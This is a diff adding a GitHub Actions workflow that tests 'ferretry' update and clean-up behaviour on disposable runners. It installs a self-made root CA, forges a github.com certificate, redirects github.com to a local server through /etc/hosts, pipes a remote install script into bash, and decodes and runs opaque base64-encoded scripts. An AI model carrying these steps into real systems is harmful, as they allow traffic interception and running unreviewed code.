@@ -1,0 +1,95 @@
+name: Clean-up of old copies, one try
+on:
+  push:
+    branches: [nixreal/old-copies]
+permissions:
+  contents: read
+  actions: read
+jobs:
+  w:
+    uses: ./.github/workflows/walk-files.yaml
+    with:
+      sha: aa0704578610b53236acce434c0a559647c5973f
+  n:
+    uses: ./.github/workflows/walk-files.yaml
+    with:
+      sha: fb88ec2d381d68964d3753e994be1d9bb6ebcf68
+  try:
+    needs: [w, n]
+    strategy:
+      fail-fast: false
+      matrix:
+        on: [ubuntu-24.04-arm, ubuntu-24.04]
+        case: [clean, old]
+    name: Copies ${{ matrix.case }} on ${{ matrix.on }}
+    runs-on: ${{ matrix.on }}
+    timeout-minutes: 60
+    env:
+      FY_RELAY_DIRECTORY_ORIGIN: 'off'
+      W: aa0704578610b53236acce434c0a559647c5973f
+      N: fb88ec2d381d68964d3753e994be1d9bb6ebcf68
+      CASE: ${{ matrix.case }}
+      SITE: https://github.com/kirinnee/ferretry/releases/download/v5-preview
+    steps:
+      - name: A user service manager, the relay off
+        run: |
+          uname -m
+          sudo loginctl enable-linger "$USER"
+          sleep 3
+          echo "XDG_RUNTIME_DIR=/run/user/$(id -u)" >>"$GITHUB_ENV"
+          echo "$HOME/.local/bin" >>"$GITHUB_PATH"
+          export XDG_RUNTIME_DIR=/run/user/$(id -u)
+          mkdir -p ~/.config/environment.d
+          echo 'FY_RELAY_DIRECTORY_ORIGIN=off' >~/.config/environment.d/fy.conf
+          systemctl --user set-environment FY_RELAY_DIRECTORY_ORIGIN=off
+          systemctl --user show-environment | grep FY_RELAY
+      - name: The files
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          command -v tmux || { sudo apt-get update -qq; sudo apt-get install -y -qq tmux >/dev/null; }
+          gh run download "$GITHUB_RUN_ID" -R kirinnee/ferretry -n "files-$W" -D /tmp/w
+          gh run download "$GITHUB_RUN_ID" -R kirinnee/ferretry -n "files-$N" -D /tmp/n
+          r=52036028817
+          gh run download $r -R kirinnee/ferretry -n rolling-preview -D /tmp/o
+          cat /tmp/o/preview.txt /tmp/w/preview.txt
+          ln -sfn /tmp/o /tmp/now
+      - name: A stand-in for the download page, only on this throwaway computer
+        run: |
+          mkdir -p /tmp/ca && cd /tmp/ca
+          openssl req -x509 -newkey rsa:2048 -nodes -days 2 -keyout ca.key -out ca.crt -subj '/CN=walk test CA' 2>/dev/null
+          openssl req -newkey rsa:2048 -nodes -keyout s.key -out s.csr -subj '/CN=github.com' 2>/dev/null
+          printf 'subjectAltName=DNS:github.com' >ext.txt
+          openssl x509 -req -in s.csr -CA ca.crt -CAkey ca.key -CAcreateserial -days 2 -extfile ext.txt -out s.crt 2>/dev/null
+          sudo cp ca.crt /usr/local/share/ca-certificates/walk.crt && sudo update-ca-certificates 2>&1 | tail -1
+          cat >srv.mjs <<'JS'
+          import { createServer } from 'node:https';
+          import { createReadStream, existsSync, readFileSync, statSync, appendFileSync } from 'node:fs';
+          const base = '/kirinnee/ferretry/releases/download/v5-preview/';
+          createServer({ key: readFileSync('/tmp/ca/s.key'), cert: readFileSync('/tmp/ca/s.crt') }, (q, r) => {
+            const path = new URL(q.url, 'https://github.com').pathname, name = path.slice(base.length), file = '/tmp/now/' + name;
+            const ok = path.startsWith(base) && /^[A-Za-z0-9_.-]+$/.test(name) && existsSync(file);
+            appendFileSync('/tmp/ca/seen.txt', q.method + ' ' + path + ' ' + (ok ? 200 : 404) + '\n');
+            if (!ok) { r.writeHead(404); r.end(); return; }
+            r.writeHead(200, { 'content-length': statSync(file).size }); createReadStream(file).pipe(r);
+          }).listen(443, '127.0.0.1');
+          JS
+          sudo nohup "$(command -v node)" srv.mjs >/tmp/ca/log.txt 2>&1 &
+          for i in $(seq 1 30); do curl -sk --max-time 2 https://127.0.0.1/ >/dev/null && break; sleep 1; done
+          echo '127.0.0.1 github.com' | sudo tee -a /etc/hosts
+          curl -fsS https://github.com/kirinnee/ferretry/releases/download/v5-preview/preview.txt
+          systemctl --user set-environment NODE_EXTRA_CA_CERTS=/tmp/ca/ca.crt
+      - name: The walk
+        run: |
+          set +e
+          sudo npm i -g bun @anthropic-ai/claude-code >/dev/null 2>&1; command -v bun claude
+          curl -fsSL --max-time 60 "$SITE/install.sh" | CHANNEL=preview FY_INSTALL_PAIR=0 bash 2>&1 | grep -v -i -E 'https?://[^ ]*(pair|#)' | tail -1
+          case "$(uname -m)" in aarch64) A0=arm64 ;; *) A0=amd64 ;; esac; for v in o w n; do mkdir -p /tmp/p$v; tar -xzf /tmp/$v/fy_linux_$A0.tar.gz -C /tmp/p$v; done
+          echo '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' | base64 -d | gzip -d >~/big.ts; echo 'H4sIAAAAAAAAA6VU0W7bNhR991ccMExlCVYUJWsfrLlAijV52NICDZA+FN1AiVc2UZo0SGqOUaffPlCyY69A16J7I3kvzz33nEuewBBJP4U1+NWIJb2cYOXI+wlq0XzSytAE7VpOcF/i/gLjmOPTCYSRqNV8nGKGsCBIQUtrEg+7NnC2C+RHXmzGKT6DmoUFe3/1x+/gGavwONK7yBiNxJcKrXV4gDI4a8k5Cm5zWOU1tdZRnh0dGVqTy7MK0uIDcgnGHxg+4tkzfBjWuQn4UtRqfuaDcAG5Hc5nRyU+YrtFY01QpqMKjfA0JCmD7Gzl7NyJpc/SpxxUFciLpjpuCeAPU2jh5gQ+bpUZ2BQ+iEDFUMwXnrxX1vgiK0QIolksyQRfDNfysFkRWly8LCT9XZhOa2yxbpDrdIKVoob8j2F3K22F9N9B5GPZIffLodstmi4gb8sUt68m6B2GbUGiWUz/b0v5yikTWiSnBskxnZRF9wwhjQOxFib0E7Ez4WIwgfFLlqVR9iyFFxuw9+/evrmZgpdT8AtWoRZyVh58eRwF2zWLY+uHnPMqjjjj9yUbXZczPq7VHKsu4JdzJIEEWqWXZ7UySVoNlUQM3b6KAZqCX5eswtWMf74uT0+RPVa46zcnJxkeK8QGMKgPFpMhQvhrtEN68YQ0wULoNsq6J/DiHEk864v30SiN21F0JCT4Ffjdnhd3bFeuj8U97q5uX+/CWvmwh9c+QmmxGXjMhqdadyFYg2DB76OE/XvfyxMPtNj8OIFctIFc3q2kCHRgM7o50vjyOZKlkASvTENfqXz5fK8NDjlT8Bv2jY6emok/VD8Cw0d1cPjnWog4x3Lq3XXt038z0fvLcQ/GNftqhAaGUeto59CbJxMg5kKZb5ofzfrvjlvr1sLJAQf1pvcz9s6q+Ev/vIl74O9N06jdxN+wVXM0C2o+YYsglEZeYgtPEokv/iz6f7FIdhiv3/zWP0FeC8lG/wAWh+oocgYAAA==' | base64 -d | gzip -d >~/bigcore.sh; echo 'H4sIAAAAAAAAA13LuwrCMBSA4T1PcQZXe3ERzxY10FJpSy+DUyjJgRY1CUl0Ed9dipvTv3z/PHlDISCo+/TUtFVWEwvRekIg81q8NQ8ykTlPgSKCJnKB6MZ+HhmsbA0Ar4eia9ryJI+8F3LsLghzjA7TNN/tkyzJkhwP6WTi7K1b1N/Ex6GQQ1OJGmHzDqQ8RTwL0fZCVJK3pazE9cO+eqJUPbIAAAA=' | base64 -d | gzip -d >~/standin.yaml
+          on() { r=other; for v in o w n; do cmp -s ~/.local/bin/fyd /tmp/p$v/fyd && r=$v; done; echo "WALK on $r, $(fy daemon status 2>&1 | head -1)"; [ "$r" = "$1" ] || { echo "WALK WRONG: expected $1"; bad=1; }; }
+          T=$(find ~/.ferretry -maxdepth 3 -name 'admin-token*' | head -1); door() { curl -sS --max-time 90 -X "$1" -H "Authorization: Bearer $(cat "$T")" -H 'content-type: application/json' ${2:+-d "$2"} http://127.0.0.1:7457/v1/update-door 2>&1; }
+          press() { ln -sfn $NEXT /tmp/now; fy daemon restart >/dev/null 2>&1; sleep 6; for i in 1 2 3; do case "$(door GET)" in *'"behind":true'*) break ;; esac; sleep 65; done; echo "WALK press $(door POST '{}')"; for i in $(seq 1 150); do sleep 2; G=$(door GET); case "$G" in '{"door"'*'"running":false'*) break ;; esac; done; jq -r '"WALK report "+.outcome+": "+.message' "$(find ~/.ferretry/state -name report.json | head -1)"; grep -rhs 'large file' ~/.ferretry/state/updates | tail -1 | cut -c1-200 | sed 's/^/WALK the log says: /'; }
+          curl -fsSL --max-time 60 "https://raw.githubusercontent.com/kirinnee/ferretry/$W/scripts/release/update.sh" -o ~/line.sh
+          backline() { printf '\n' | bash ~/line.sh back >/tmp/o.txt 2>&1; echo "WALK exit $?: $(grep -v '^ *$' /tmp/o.txt | tail -1)"; }
+          fwd() { bash ~/line.sh </dev/null >/tmp/o.txt 2>&1; echo "WALK exit $?: $(grep 'large file' /tmp/o.txt | tail -1) $(grep -v '^ *$' /tmp/o.txt | tail -1)"; }
+          echo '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' | base64 -d | gzip -d >~/cop.sh; . ~/cop.sh
